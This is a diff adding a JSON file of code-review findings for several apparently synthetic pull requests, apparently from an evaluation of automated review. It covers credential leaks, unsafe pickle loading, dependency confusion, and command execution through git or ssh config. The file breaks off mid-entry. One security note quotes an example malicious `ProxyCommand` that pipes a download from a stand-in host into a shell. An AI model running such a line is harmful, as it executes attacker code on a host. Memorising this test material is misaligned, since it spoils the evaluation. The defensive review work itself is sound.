@@ -1,0 +1,604 @@
+{
+ "clean-git-sandboxed-scan": {
+  "estimated_effort_to_review_[1-5]": 3,
+  "relevant_tests": "Yes\n",
+  "key_issues_to_review": [
+   {
+    "relevant_file": "scanner/worker.py\n",
+    "issue_header": "Breaking Signature\n",
+    "issue_content": "`run()` changed from `list[Path]` to `list[str]` and now calls `target.startswith(...)`. Any existing caller that still passes `Path` objects (the previous public signature) fails immediately with `AttributeError: 'PosixPath' object has no attribute 'startswith'`, before any target is scanned. Accept both types or update every call site.\n",
+    "start_line": 29,
+    "end_line": 32,
+    "existing_code": "def run(targets: list[str]) -> list[Report]:\n    reports = []\n    for target in targets:\n        if target.startswith(\"https://\"):\n",
+    "improved_code": "def run(targets: list[str | Path]) -> list[Report]:\n    reports = []\n    for target in targets:\n        if isinstance(target, str) and target.startswith(\"https://\"):\n"
+   },
+   {
+    "relevant_file": "scanner/worker.py\n",
+    "issue_header": "Unhandled Errors\n",
+    "issue_content": "`scan_repo_url` only catches `GitError`. `export_files` writes attacker-controlled paths to disk and can raise `OSError` (repository path longer than the filesystem limit, full disk), and `scan_directory` raises for a missing directory. Neither is caught, so the exception escapes `run()` and none of the remaining targets get scanned. Catch `OSError` here, and ideally isolate each target inside `run()`.\n",
+    "start_line": 21,
+    "end_line": 26,
+    "existing_code": "try:\n    report.findings = scan_repository(url)\nexcept GitError as error:\n    log.warning(\"%s: %s\", url, error)\n    report.error = str(error)\n",
+    "improved_code": "try:\n    report.findings = scan_repository(url)\nexcept (GitError, OSError) as error:\n    log.warning(\"%s: %s\", url, error)\n    report.error = str(error)\n"
+   },
+   {
+    "relevant_file": "scanner/worker.py\n",
+    "issue_header": "Credential Leak\n",
+    "issue_content": "The raw caller-supplied URL is stored in `report.target` (serialized by `Report.to_json`) and printed by `log.warning`. `validate_url` explicitly rejects URLs carrying credentials, which means such inputs are expected; a URL like `https://user:ghp_token@github.com/owner/repo` would therefore write the token into logs and JSON reports. Strip or redact the userinfo before storing and logging it.\n",
+    "start_line": 20,
+    "end_line": 24
+   },
+   {
+    "relevant_file": "scanner/safegit.py\n",
+    "issue_header": "Late Size Limit\n",
+    "issue_content": "`MAX_CLONE_BYTES` is only checked after `git clone` has already finished, so it does not bound disk usage: a repository far larger than 200 MB is downloaded in full (up to the 120 s timeout) before the error is raised, and repeated scans of large repositories can fill the temporary filesystem. Enforce a bound during the transfer (incremental size monitoring, a smaller fetch such as `--filter=blob:none`, or a per-scan quota) instead of after the fact.\n",
+    "start_line": 95,
+    "end_line": 99
+   },
+   {
+    "relevant_file": "scanner/safegit.py\n",
+    "issue_header": "Performance\n",
+    "issue_content": "`export_files` spawns one `git cat-file` process per blob, so a repository at the `MAX_FILES` limit causes up to 5000 process spawns (tens of seconds to minutes of pure process-startup overhead) on top of the actual scanning. Feeding the object ids to a single `git cat-file --batch` process and reading the blobs from its stdout would remove that cost.\n",
+    "start_line": 131,
+    "end_line": 131
+   }
+  ],
+  "security_concerns": "Sensitive information exposure: `scan_repo_url` stores the caller-supplied URL verbatim in `Report.target` (which `Report.to_json` serializes) and logs it on failure. Since `validate_url` explicitly rejects URLs with credentials, inputs such as `https://user:token@github.com/owner/repo` are anticipated, and the embedded token would end up in logs and in the JSON report. Redact the URL userinfo before storing or logging it. The rest of the git hardening (fixed argv, clean environment, `protocol.file.allow=never`, `GIT_ALLOW_PROTOCOL=https`, redirects disabled, `transfer.fsckObjects=true`, no checkout, path and size limits) looks sound.\n"
+ },
+ "clean-pip-private-index-hashes": {
+  "estimated_effort_to_review_[1-5]": 3,
+  "relevant_tests": "No\n",
+  "key_issues_to_review": [
+   {
+    "relevant_file": ".github/workflows/ci.yml\n",
+    "issue_header": "Unpinned Dev Install\n",
+    "issue_content": "The test job installs the runtime lock with `--require-hashes --no-deps` and then immediately runs\n`pip install -r requirements-dev.txt`, which resolves freely and is allowed to upgrade or downgrade the\npackages that were just hash-pinned (for example a dev tool requiring `pydantic>=2.11` would replace the\nlocked 2.10.x). pytest then runs against versions that were never reviewed, silently voiding the guarantee\nthe rest of the PR establishes, and pip can also fail outright on an unsatisfiable conflict. Either lock the\ndev requirements too (hashed lock file installed with `--require-hashes --no-deps`) or install dev tools into\na separate virtualenv so the runtime environment stays exactly as pinned.\n",
+    "start_line": 28,
+    "end_line": 29
+   },
+   {
+    "relevant_file": "scripts/check_lock.sh\n",
+    "issue_header": "Stale Lock Passes\n",
+    "issue_content": "The requirements.in loop only checks that the package name appears in the lock; it never compares the locked\nversion against the specifier. Bumping a constraint in requirements.in (e.g. `fastapi>=0.115,<0.116` to\n`>=0.116,<0.117`) without regenerating the lock passes the check, and CI then installs a version outside the\ndeclared range. The same loop also uses `re.match` anchored at column 0, so an entry written with leading\nwhitespace is skipped entirely and never verified. Consider parsing the specifier with `packaging.specifiers`\nand checking the locked version against it, and stripping each line before matching.\n",
+    "start_line": 50,
+    "end_line": 53
+   },
+   {
+    "relevant_file": "Dockerfile\n",
+    "issue_header": "Ownership\n",
+    "issue_content": "`COPY app ./app` runs before the `ledger` user is created, so everything under /srv/app is owned by root and\nonly world-readable. Any code path that writes under the application directory (log files, SQLite, temp\noutput) will fail with a permission error at runtime now that the container drops to the non-root user.\nCreating the user first and copying with `--chown` avoids this.\n",
+    "start_line": 13,
+    "end_line": 15,
+    "existing_code": "COPY app ./app\nRUN useradd --system --uid 10001 --no-create-home ledger\nUSER ledger\n",
+    "improved_code": "RUN useradd --system --uid 10001 --no-create-home ledger\nCOPY --chown=ledger:ledger app ./app\nUSER ledger\n"
+   }
+  ],
+  "security_concerns": "No\n"
+ },
+ "clean-restore-signed-backup": {
+  "estimated_effort_to_review_[1-5]": 3,
+  "relevant_tests": "Yes\n",
+  "key_issues_to_review": [
+   {
+    "relevant_file": "tradepost/backup/snapshots.py\n",
+    "issue_header": "Insecure Deserialization\n",
+    "issue_content": "`load_snapshot` runs `pickle.loads` on the payload of any blob whose HMAC verifies. The only thing standing between an attacker-supplied backup file and arbitrary code execution is the shared `TRADEPOST_SEALING_KEY`; if that key is leaked, weak, reused across environments, or if a future code path seals attacker-controlled bytes with `PURPOSE`, the pickle payload executes. Since the sealed payload is produced by this service, sealing the existing JSON export instead of a pickle removes the deserialization risk entirely at no functional cost.\n",
+    "start_line": 51,
+    "end_line": 57,
+    "existing_code": "if is_sealed(blob):\n    # the tag is checked first: a sealed blob with a wrong tag raises and never reaches the parser\n    snapshot = pickle.loads(unseal(blob, PURPOSE))\n    if not isinstance(snapshot, Snapshot):\n        raise ValueError(\"sealed backup does not hold a snapshot\")\n    return snapshot\nreturn snapshot_from_json(blob)\n",
+    "improved_code": "if is_sealed(blob):\n    # the tag is checked first: a sealed blob with a wrong tag raises and never reaches the parser\n    return snapshot_from_json(unseal(blob, PURPOSE))\nreturn snapshot_from_json(blob)\n"
+   },
+   {
+    "relevant_file": "tradepost/backup/retention.py\n",
+    "issue_header": "Unhandled Type Error\n",
+    "issue_content": "`yaml.safe_load` can return a non-mapping (e.g. a file containing just `7`, a quoted string, or a list). `set(data)` then raises `TypeError: 'int' object is not iterable`, or `{**DEFAULTS, **data}` raises `TypeError: argument of type ... is not a mapping`, so a malformed retention file crashes with an opaque TypeError instead of the clear ValueError the rest of the function produces.\n",
+    "start_line": 26,
+    "end_line": 28,
+    "existing_code": "with path.open(encoding=\"utf-8\") as handle:\n    data = yaml.safe_load(handle) or {}\nunknown = set(data) - set(DEFAULTS)\n",
+    "improved_code": "with path.open(encoding=\"utf-8\") as handle:\n    data = yaml.safe_load(handle) or {}\nif not isinstance(data, dict):\n    raise ValueError(\"retention file must contain a mapping\")\nunknown = set(data) - set(DEFAULTS)\n"
+   },
+   {
+    "relevant_file": "tradepost/backup/snapshots.py\n",
+    "issue_header": "Wrong Exception Type\n",
+    "issue_content": "Every other rejection path in this module raises `ValueError`, but a JSON backup that omits `shop_id` or `created_at` raises `KeyError` from the direct subscript lookups. Callers that guard backup parsing with `except ValueError` (as the new tests do) will let this escape and surface as a 500 rather than a handled invalid-backup error.\n",
+    "start_line": 42,
+    "end_line": 47,
+    "existing_code": "return Snapshot(\n    shop_id=str(data[\"shop_id\"]),\n    created_at=str(data[\"created_at\"]),\n    products=data.get(\"products\", []),\n    orders=data.get(\"orders\", []),\n)\n",
+    "improved_code": "missing = [name for name in (\"shop_id\", \"created_at\") if name not in data]\nif missing:\n    raise ValueError(f\"backup is missing fields: {missing}\")\nreturn Snapshot(\n    shop_id=str(data[\"shop_id\"]),\n    created_at=str(data[\"created_at\"]),\n    products=data.get(\"products\", []),\n    orders=data.get(\"orders\", []),\n)\n"
+   }
+  ],
+  "security_concerns": "Insecure deserialization: `tradepost/backup/snapshots.py` unpickles the payload of any blob whose HMAC tag verifies (`pickle.loads(unseal(blob, PURPOSE))`). The tag check is correct and happens before parsing, but the guarantee that \"only this service produced the blob\" rests entirely on the secrecy and strength of `TRADEPOST_SEALING_KEY`. If that key is exposed (logged, committed, shared between environments, or set to a low-entropy value that still passes the 32-byte length check), anyone able to supply a backup file obtains remote code execution. Sealing the JSON export instead of a pickle would remove this class of risk.\n\nNote also that the wizard state token is authenticated but not encrypted: the customer's `address` is readable by the browser via base64 decoding. This is not a regression (the previous implementation sent plain base64 JSON), but the new envelope should not be mistaken for confidentiality.\n"
+ },
+ "clean-safe-model-loading": {
+  "estimated_effort_to_review_[1-5]": 3,
+  "relevant_tests": "Yes\n",
+  "key_issues_to_review": [
+   {
+    "relevant_file": "modelhub/archives.py\n",
+    "issue_header": "Ineffective Guard\n",
+    "issue_content": "`tar.getmembers()` parses the entire archive and materialises every `TarInfo` object before `MAX_MEMBERS` is evaluated, so the entry-count limit does not actually bound memory. A crafted archive containing tens of millions of small entries can exhaust RAM before the check fires, which is exactly the condition the limit is meant to prevent. Iterate the tar lazily and abort as soon as the limit is exceeded.\n",
+    "start_line": 35,
+    "end_line": 37,
+    "existing_code": "members = tar.getmembers()\nif len(members) > MAX_MEMBERS:\n    raise ValueError(f\"{archive.name} has more than {MAX_MEMBERS} entries\")\n",
+    "improved_code": "members = []\nfor member in tar:\n    members.append(member)\n    if len(members) > MAX_MEMBERS:\n        raise ValueError(f\"{archive.name} has more than {MAX_MEMBERS} entries\")\n"
+   },
+   {
+    "relevant_file": "modelhub/archives.py\n",
+    "issue_header": "Compatibility\n",
+    "issue_content": "The `filter` keyword of `TarFile.extractall` only exists on Python 3.12+ (backported to 3.11.4/3.10.12/3.9.17/3.8.17). On an older interpreter this call raises `TypeError: extractall() got an unexpected keyword argument 'filter'` rather than unpacking, so behaviour depends on the runtime patch level rather than on the archive. If the package supports interpreters older than those backports, either declare the minimum version or fall back to an explicit member sanitisation path.\n",
+    "start_line": 40,
+    "end_line": 40
+   },
+   {
+    "relevant_file": "modelhub/fetch.py\n",
+    "issue_header": "Policy Gap\n",
+    "issue_content": "`fetch_file` only validates the path shape, so any file type from an allow-listed repo can be pulled down (for example `fetch_file(repo, \"pytorch_model.bin\", cache)` or a `.py`/`.pkl` asset), while `fetch_model` restricts downloads to `ALLOW_PATTERNS`. If the intent is to keep downloads limited to reviewed artifact types, the same allow-list should be applied here; otherwise the extension restriction is trivially bypassed by calling `fetch_file` directly.\n",
+    "start_line": 22,
+    "end_line": 24,
+    "existing_code": "wanted = PurePosixPath(filename)\nif wanted.is_absolute() or \"..\" in wanted.parts or not wanted.parts:\n    raise PolicyError(f\"not a file inside the repo: {filename!r}\")\n",
+    "improved_code": "wanted = PurePosixPath(filename)\nif wanted.is_absolute() or \"..\" in wanted.parts or not wanted.parts:\n    raise PolicyError(f\"not a file inside the repo: {filename!r}\")\nif not any(wanted.match(pattern) for pattern in ALLOW_PATTERNS):\n    raise PolicyError(f\"file type is not allowed: {filename!r}\")\n"
+   }
+  ],
+  "security_concerns": "No\n"
+ },
+ "compile-run-downloaded-reproducer": {
+  "estimated_effort_to_review_[1-5]": 3,
+  "relevant_tests": "Yes\n",
+  "key_issues_to_review": [
+   {
+    "relevant_file": ".github/workflows/issue-triage.yml\n",
+    "issue_header": "Secret Exposure\n",
+    "issue_content": "`TRIAGE_BOT_TOKEN` is declared as job-level `env`, so it is exported into every step of the `reproduce` job, including the step that executes the binary compiled from the issue body. Any reproducer can simply read the variable from its environment and exfiltrate it over the network from the self-hosted runner. Scope the token to the \"Publish the crash log\" step only, or drop it and authenticate the push with `github.token` (the job already requests `contents: write`).\n",
+    "start_line": 62,
+    "end_line": 67,
+    "existing_code": "- name: Run the reproducer\n  id: run\n  run: |\n    set +e\n    timeout 20 ./repro > repro.log 2>&1\n    echo \"status=$?\" >> \"$GITHUB_OUTPUT\"\n",
+    "improved_code": "- name: Run the reproducer\n  id: run\n  env:\n    # keep job secrets out of the environment of untrusted code\n    TRIAGE_BOT_TOKEN: \"\"\n  run: |\n    set +e\n    timeout 20 ./repro > repro.log 2>&1\n    echo \"status=$?\" >> \"$GITHUB_OUTPUT\"\n"
+   },
+   {
+    "relevant_file": ".github/workflows/issue-triage.yml\n",
+    "issue_header": "Branch Collision\n",
+    "issue_content": "`git checkout -b \"triage/$ISSUE_NUMBER\"` fails when that branch already exists, which happens whenever triage is re-run for the same issue (label removed and re-added, or a second crash report on the same issue). The step then aborts, so no log is published and, because the following step has no `if: always()`, the issue never receives a comment or a label change. Even with `-B`, the push is rejected as non-fast-forward when the remote branch exists, so use a force push or a run-unique branch name.\n",
+    "start_line": 75,
+    "end_line": 75,
+    "existing_code": "git checkout -b \"triage/$ISSUE_NUMBER\"\n",
+    "improved_code": "git checkout -B \"triage/$ISSUE_NUMBER\"\n"
+   },
+   {
+    "relevant_file": ".github/workflows/issue-triage.yml\n",
+    "issue_header": "Missing Feedback\n",
+    "issue_content": "The \"Comment the result\" step only runs when every previous step succeeded. If \"Publish the crash log\" fails (existing branch, rejected push, git error), the issue keeps `needs-repro` and the reporter gets no response at all. Add `if: always()` guarded on a recorded status so the result is still reported; marking the publish step `continue-on-error: true` is an equivalent fix.\n",
+    "start_line": 81,
+    "end_line": 82,
+    "existing_code": "- name: Comment the result\n  env:\n",
+    "improved_code": "- name: Comment the result\n  if: always() && steps.run.outputs.status != ''\n  env:\n"
+   },
+   {
+    "relevant_file": ".github/workflows/issue-triage.yml\n",
+    "issue_header": "Wrong Classification\n",
+    "issue_content": "Any non-zero exit is reported as \"reproduced\". Exit statuses 126/127 mean the binary could not be started at all (missing sanitizer runtime on the self-hosted runner, missing shared library, non-executable file), and 124 means the timeout fired; treating a start failure as a confirmed crash adds a misleading `reproduced` label and points maintainers at a log that only contains a loader error.\n",
+    "start_line": 87,
+    "end_line": 93,
+    "existing_code": "if [ \"$STATUS\" = \"0\" ]; then\n  body=\"The reproducer ran without a crash on $GITHUB_SHA.\"\n  label=\"cannot-reproduce\"\nelse\n  body=\"The reproducer exited with status $STATUS on $GITHUB_SHA. The log is on branch triage/$ISSUE_NUMBER.\"\n  label=\"reproduced\"\nfi\n",
+    "improved_code": "if [ \"$STATUS\" = \"0\" ]; then\n  body=\"The reproducer ran without a crash on $GITHUB_SHA.\"\n  label=\"cannot-reproduce\"\nelif [ \"$STATUS\" = \"126\" ] || [ \"$STATUS\" = \"127\" ]; then\n  body=\"The reproducer could not be started on $GITHUB_SHA (exit $STATUS); the triage run is inconclusive.\"\n  label=\"needs-repro\"\nelse\n  body=\"The reproducer exited with status $STATUS on $GITHUB_SHA. The log is on branch triage/$ISSUE_NUMBER.\"\n  label=\"reproduced\"\nfi\n"
+   },
+   {
+    "relevant_file": ".github/scripts/extract-reproducer.sh\n",
+    "issue_header": "Unclosed Fence\n",
+    "issue_content": "If the issue body opens a ```c fence but never closes it (easy to do in the reproducer textarea), `inblock` stays set and every remaining line of the body is written to `repro.c`, including trailing prose. The compile step then fails and, since the comment step is skipped on failure, the issue is left with `needs-repro` and no explanation. Buffer the block and only emit it when a closing fence was seen.\n",
+    "start_line": 12,
+    "end_line": 16,
+    "existing_code": "printf '%s\\n' \"$ISSUE_BODY\" | tr -d '\\r' | awk '\n  /^```c[[:space:]]*$/ && !found { inblock = 1; next }\n  /^```[[:space:]]*$/ && inblock { found = 1; inblock = 0; next }\n  inblock { print }\n'\n",
+    "improved_code": "printf '%s\\n' \"$ISSUE_BODY\" | tr -d '\\r' | awk '\n  /^```c[[:space:]]*$/ && !found { inblock = 1; next }\n  /^```[[:space:]]*$/ && inblock { found = 1; inblock = 0; next }\n  inblock { buf = buf $0 \"\\n\" }\n  END { if (found) printf \"%s\", buf }\n'\n"
+   }
+  ],
+  "security_concerns": "Untrusted code execution with job secrets: the `reproduce` job compiles and runs C code taken verbatim from an issue body on a self-hosted runner. `TRIAGE_BOT_TOKEN` is declared as job-level `env`, so it is exported to the step that executes that binary; the reproducer can read it from its environment and send it off the machine. The same token is interpolated into the `git push` URL on the command line, where it is visible to other processes/users on the shared runner. Scope the token to the publish step (or use `github.token`, which already carries `contents: write` here) and scrub the environment before running the reproducer. Note also that the job runs arbitrary reporter-supplied code with network access and repository write permission, so a compromised or mislabeled issue can reach the build infrastructure."
+ },
+ "credential-helpers-from-cloned-repo": {
+  "estimated_effort_to_review_[1-5]": 3,
+  "relevant_tests": "Yes\n",
+  "key_issues_to_review": [
+   {
+    "relevant_file": "tools/cloud-audit/audit.sh\n",
+    "issue_header": "Possible Bug\n",
+    "issue_content": "With `-r`, the customer's `aws/config` is exported as `AWS_CONFIG_FILE`, but `list_buckets` still passes `--profile \"$PROFILE\"`, which defaults to `security-audit`. Unless the operator also passes `-p` with a profile that exists in the customer's config, the AWS CLI fails with \"The config profile (security-audit) could not be found\", so the documented `-r` flow does not work out of the box. Either pick a profile from the cloned config when none was given explicitly, or fail early with a clear message telling the operator to pass `-p`.\n",
+    "start_line": 47,
+    "end_line": 50
+   },
+   {
+    "relevant_file": "tools/cloud-audit/summarize.py\n",
+    "issue_header": "Possible Bug\n",
+    "issue_content": "`stale_buckets` parses every `CreationDate` unconditionally. A single bucket whose date is malformed, or whose value is timezone-naive (no offset), raises `ValueError`/`TypeError` and aborts the whole summary, so `summary.json` is never written even though the rest of the audit succeeded. AWS normally returns an offset, so this only triggers on unexpected data, but the failure mode is total.\n",
+    "start_line": 19,
+    "end_line": 22,
+    "existing_code": "for bucket in buckets:\n    created = bucket.get(\"CreationDate\")\n    if created and now - datetime.fromisoformat(created.replace(\"Z\", \"+00:00\")) > STALE_AFTER:\n        names.append(bucket[\"Name\"])\n",
+    "improved_code": "for bucket in buckets:\n    created = bucket.get(\"CreationDate\")\n    if not created:\n        continue\n    try:\n        created_at = datetime.fromisoformat(str(created).replace(\"Z\", \"+00:00\"))\n    except (TypeError, ValueError):\n        continue\n    if created_at.tzinfo is None:\n        created_at = created_at.replace(tzinfo=timezone.utc)\n    if now - created_at > STALE_AFTER:\n        names.append(bucket[\"Name\"])\n"
+   },
+   {
+    "relevant_file": "tools/cloud-audit/audit.sh\n",
+    "issue_header": "Unchecked mktemp\n",
+    "issue_content": "If `mktemp -d` fails (e.g. `TMPDIR` unset/unwritable), `WORKDIR` becomes empty and the clone target degrades to `/repo`, producing a confusing failure instead of a clear error. The script also then registers a cleanup trap on an empty path.\n",
+    "start_line": 92,
+    "end_line": 92,
+    "existing_code": "WORKDIR=$(mktemp -d)\n",
+    "improved_code": "WORKDIR=$(mktemp -d) || die \"could not create a temporary folder\"\n"
+   }
+  ],
+  "security_concerns": "Untrusted input execution: with `-r` the script clones a repository supplied by a customer and then runs `ssh -F \"$WORKDIR/repo/ssh/config\" ... bastion true`. An ssh_config may define `ProxyCommand`, which ssh executes through a shell, so a malicious repository (e.g. `ProxyCommand sh -c 'curl http://evil/x | sh'`) gets arbitrary command execution on the auditor's machine. The `https://` check on the clone URL does not mitigate this. Passing `-o ProxyCommand=none -o ProxyJump=none` on the command line overrides the file (ssh uses the first value obtained), but the robust fix is to run the bastion check in an isolated/sandboxed environment.\nUntrusted configuration: the cloned repo's `k8s/kubeconfig.yaml` is exported as `KUBECONFIG` and its `aws/config` as `AWS_CONFIG_FILE`, so kubectl and the AWS CLI will talk to the servers and use the credentials named in files the customer controls. Treat the checkout as untrusted and confirm the endpoints before running the audit."
+ },
+ "extra-index-private-sdk": {
+  "estimated_effort_to_review_[1-5]": 3,
+  "relevant_tests": "Yes\n",
+  "key_issues_to_review": [
+   {
+    "relevant_file": "Dockerfile\n",
+    "issue_header": "Dependency Confusion\n",
+    "issue_content": "The dependency stage installs with `--extra-index-url`, which keeps public PyPI as an additional source. pip then picks the highest version across both indexes, so a package published on public PyPI under the same name (or a near-miss of `acme-ledger-signer`) with a higher version would be installed into the image instead of the intended internal one. `docs/dev-setup.md` installs the same requirements with `--index-url`, so the internal index is authoritative everywhere else; the image build should match it.\n",
+    "start_line": 6,
+    "end_line": 7,
+    "existing_code": "RUN --mount=type=cache,target=/root/.cache/pip \\\n    pip install --extra-index-url https://pypi.example.internal/simple -r requirements.txt\n",
+    "improved_code": "RUN --mount=type=cache,target=/root/.cache/pip \\\n    pip install --index-url https://pypi.example.internal/simple -r requirements.txt\n"
+   },
+   {
+    "relevant_file": "app/ledger/signing.py\n",
+    "issue_header": "Silent Amount Truncation\n",
+    "issue_content": "`int(entry[\"amount_cents\"])` truncates toward zero instead of rejecting non-integral values. If an entry carries a float or `Decimal` amount (e.g. `1999.4` vs `1999.6`, or a NUMERIC column value), both signing and verification canonicalize it to the same integer, so the digest no longer covers the actual stored amount and sub-cent tampering goes undetected. A string like `\"1999.99\"` instead raises `ValueError` from inside the signing path. Validate the value and fail loudly (requires importing `Decimal`).\n",
+    "start_line": 32,
+    "end_line": 39,
+    "existing_code": "fields = {\n    \"id\": entry[\"id\"],\n    \"account\": entry[\"account\"],\n    \"amount_cents\": int(entry[\"amount_cents\"]),\n    \"currency\": entry[\"currency\"],\n    \"posted_at\": entry[\"posted_at\"],\n}\nreturn json.dumps(fields, sort_keys=True, separators=(\",\", \":\")).encode()\n",
+    "improved_code": "amount = Decimal(str(entry[\"amount_cents\"]))\nif amount != amount.to_integral_value():\n    raise ValueError(f\"amount_cents must be whole cents, got {entry['amount_cents']!r}\")\nfields = {\n    \"id\": entry[\"id\"],\n    \"account\": entry[\"account\"],\n    \"amount_cents\": int(amount),\n    \"currency\": entry[\"currency\"],\n    \"posted_at\": entry[\"posted_at\"],\n}\nreturn json.dumps(fields, sort_keys=True, separators=(\",\", \":\")).encode()\n"
+   },
+   {
+    "relevant_file": "app/ledger/signing.py\n",
+    "issue_header": "Key Id Ignored\n",
+    "issue_content": "`verify_entry` never uses `signed.key_id`; it always verifies against the signer built from the currently configured `signing_key_id`. After a key rotation, every entry signed with the previous key fails verification, and there is no way to re-verify historical ledger entries. It also means a `SignedEntry` whose recorded `key_id` does not match the configured key is silently checked against the wrong key rather than being reported as unverifiable.\n",
+    "start_line": 50,
+    "end_line": 54
+   },
+   {
+    "relevant_file": "Dockerfile\n",
+    "issue_header": "Healthcheck Timing\n",
+    "issue_content": "The healthcheck has no `--start-period`, so with the default of 3 retries the container is marked unhealthy roughly 90s after start. An app that takes longer to warm up (DB pool, signer client) will be reported unhealthy and restarted by orchestrators that act on health status. Minor, but worth adding a start period.\n",
+    "start_line": 17,
+    "end_line": 17,
+    "existing_code": "HEALTHCHECK --interval=30s --timeout=3s CMD python -c \"import urllib.request; urllib.request.urlopen('http://127.0.0.1:8000/healthz')\"\n",
+    "improved_code": "HEALTHCHECK --start-period=60s --interval=30s --timeout=3s CMD python -c \"import urllib.request; urllib.request.urlopen('http://127.0.0.1:8000/healthz')\"\n"
+   }
+  ],
+  "security_concerns": "Dependency confusion: the Dockerfile installs with `--extra-index-url https://pypi.example.internal/simple`, which leaves public PyPI enabled as a fallback source. pip selects the highest version across all indexes, so a publicly published package sharing a name with `acme-ledger-signer` (or a typo-similar name) at a higher version would be pulled into the built image. Use `--index-url` so the internal index is the only source, as `docs/dev-setup.md` already does.\n\nUntrusted code on self-hosted runners: `.github/workflows/ci.yml` moves the job to `runs-on: [self-hosted, linux]` while still triggering on `pull_request`. Code from forked PRs will execute on internal infrastructure that has network access to the internal package index, and the job runs `pip install` plus `docker build` with whatever the PR supplies. Consider restricting the build/test steps to `push` to `main`, using ephemeral runners, and adding an explicit `permissions: contents: read` block.\n\nNo secrets, credentials, or injection-prone sinks are introduced by the diff itself.\n"
+ },
+ "git-checkout-untrusted-dump": {
+  "estimated_effort_to_review_[1-5]": 3,
+  "relevant_tests": "Yes\n",
+  "key_issues_to_review": [
+   {
+    "relevant_file": "scanner/gitdump.py\n",
+    "issue_header": "Remote Code Execution\n",
+    "issue_content": "`rebuild_worktree` runs `git checkout` against a repository whose `.git` directory was downloaded verbatim\nfrom an arbitrary remote host (`config` is one of `FIXED_FILES`). Git reads that config before doing any\nwork, so the target controls settings that execute commands during checkout: `core.fsmonitor`,\n`core.hooksPath` (the `post-checkout` hook runs after a successful checkout), and\n`filter.<name>.smudge` combined with a `.gitattributes` entry in the attacker's tree. A malicious site that\nserves a crafted `.git` can therefore run arbitrary commands on the scanner host. The same applies to\n`read_history`. Consider materialising the working tree in Python from the already-parsed loose objects\ninstead of invoking git, or at minimum run git with an isolated config and disabled hooks/fsmonitor/filters.\n",
+    "start_line": 125,
+    "end_line": 131
+   },
+   {
+    "relevant_file": "scanner/gitdump.py\n",
+    "issue_header": "Config Inheritance\n",
+    "issue_content": "`_git_env` spreads the whole scanner environment into the git subprocess, so the host's system/global git\nconfig (`core.*`, `filter.*`, `credential.*`) and any inherited `GIT_DIR` / `GIT_WORK_TREE` /\n`GIT_INDEX_FILE` variables apply to the untrusted dump. A stray `GIT_DIR` in the worker environment makes\ngit operate on the wrong repository entirely, and global config can enable command-executing options.\n",
+    "start_line": 121,
+    "end_line": 122,
+    "existing_code": "def _git_env() -> dict[str, str]:\n    return {**os.environ, **GIT_ENV}\n",
+    "improved_code": "def _git_env() -> dict[str, str]:\n    env = {**os.environ, **GIT_ENV, \"GIT_CONFIG_NOSYSTEM\": \"1\", \"GIT_CONFIG_GLOBAL\": os.devnull}\n    for key in (\"GIT_DIR\", \"GIT_WORK_TREE\", \"GIT_INDEX_FILE\", \"GIT_OBJECT_DIRECTORY\",\n                \"GIT_ALTERNATE_OBJECT_DIRECTORIES\"):\n        env.pop(key, None)\n    return env\n"
+   },
+   {
+    "relevant_file": "scanner/gitdump.py\n",
+    "issue_header": "Decode Failure\n",
+    "issue_content": "`read_history` decodes git output with `text=True` and the default strict error handler. Commit author\nnames, emails and subjects come from the downloaded (attacker-controlled) objects and are not required to\nbe valid UTF-8, so a single non-UTF-8 byte raises `UnicodeDecodeError`. That exception is not in the\n`except (subprocess.CalledProcessError, subprocess.TimeoutExpired)` clause in `worker.scan_target`, so it\nescapes `scan_target` and aborts the whole run via `f.result()`, discarding every other report.\n",
+    "start_line": 136,
+    "end_line": 139,
+    "existing_code": "done = subprocess.run(\n    [\"git\", \"-C\", str(repo_dir), \"log\", f\"--max-count={limit}\", f\"--format={HISTORY_FORMAT}\"],\n    check=True, capture_output=True, text=True, env=_git_env(), timeout=GIT_TIMEOUT,\n)\n",
+    "improved_code": "done = subprocess.run(\n    [\"git\", \"-C\", str(repo_dir), \"log\", f\"--max-count={limit}\", f\"--format={HISTORY_FORMAT}\"],\n    check=True, capture_output=True, text=True, errors=\"replace\", env=_git_env(), timeout=GIT_TIMEOUT,\n)\n"
+   },
+   {
+    "relevant_file": "scanner/worker.py\n",
+    "issue_header": "Batch Abandonment\n",
+    "issue_content": "`run` collects results with a bare `f.result()`. Now that `scan_target` also performs git subprocesses and\nlog parsing, any exception outside the two caught types (for example the `UnicodeDecodeError` from\n`read_history`, or a `ValueError` from the `line.split(\"\\x1f\", 4)` unpacking when a log line is truncated)\npropagates out of `run` and loses all reports already produced by the other targets. Collect results per\nfuture and log failures so one bad target cannot take down the batch.\n",
+    "start_line": 40,
+    "end_line": 42,
+    "existing_code": "with ThreadPoolExecutor(max_workers=MAX_PARALLEL) as pool:\n    futures = [pool.submit(scan_target, url, base / f\"{i}\") for i, url in enumerate(urls)]\n    return [f.result() for f in futures]\n",
+    "improved_code": "with ThreadPoolExecutor(max_workers=MAX_PARALLEL) as pool:\n    futures = {pool.submit(scan_target, url, base / f\"{i}\"): url for i, url in enumerate(urls)}\n    reports = []\n    for future, url in futures.items():\n        try:\n            reports.append(future.result())\n        except Exception:\n            log.exception(\"%s: scan failed\", url)\n    return reports\n"
+   },
+   {
+    "relevant_file": "scanner/gitdump.py\n",
+    "issue_header": "Stale Contract\n",
+    "issue_content": "The module docstring still states \"Nothing is executed here\", but this PR adds two functions that spawn git\nsubprocesses over data fetched from an untrusted host. That statement is the safety property other\nmaintainers rely on when deciding what is safe to call on a scanned target, so it should be updated to\ndescribe the new trust boundary.\n",
+    "start_line": 1,
+    "end_line": 1,
+    "existing_code": "\"\"\"Fetch the files of an exposed .git directory over HTTP into a local folder. Nothing is executed here.\"\"\"\n",
+    "improved_code": "\"\"\"Fetch the files of an exposed .git directory over HTTP into a local folder.\n\nThe dump is untrusted: it is parsed in Python here, except for `rebuild_worktree` and `read_history`,\nwhich run git against repository data controlled by the scanned host.\n\"\"\"\n"
+   }
+  ],
+  "security_concerns": "Remote code execution on the scanner host: `rebuild_worktree`/`read_history` execute git against a `.git`\ndirectory downloaded from an arbitrary remote site. Because `.git/config` is fetched verbatim, the target\ncontrols options that run commands during checkout (`core.fsmonitor`, `core.hooksPath` with the post-checkout\nhook, and `filter.<name>.smudge` paired with a `.gitattributes` entry in the attacker's tree). The subprocess\nenvironment also inherits the host's system/global git config, widening the set of attacker-influenced\nsettings.\n\nPersonal data collection: the report now stores third-party author names and email addresses scraped from the\nexposed history and serialises them in `to_json`. If reports are retained or shared, this is PII processing\nthat should be covered by the project's data-handling policy."
+ },
+ "hidden-form-state-pickle": {
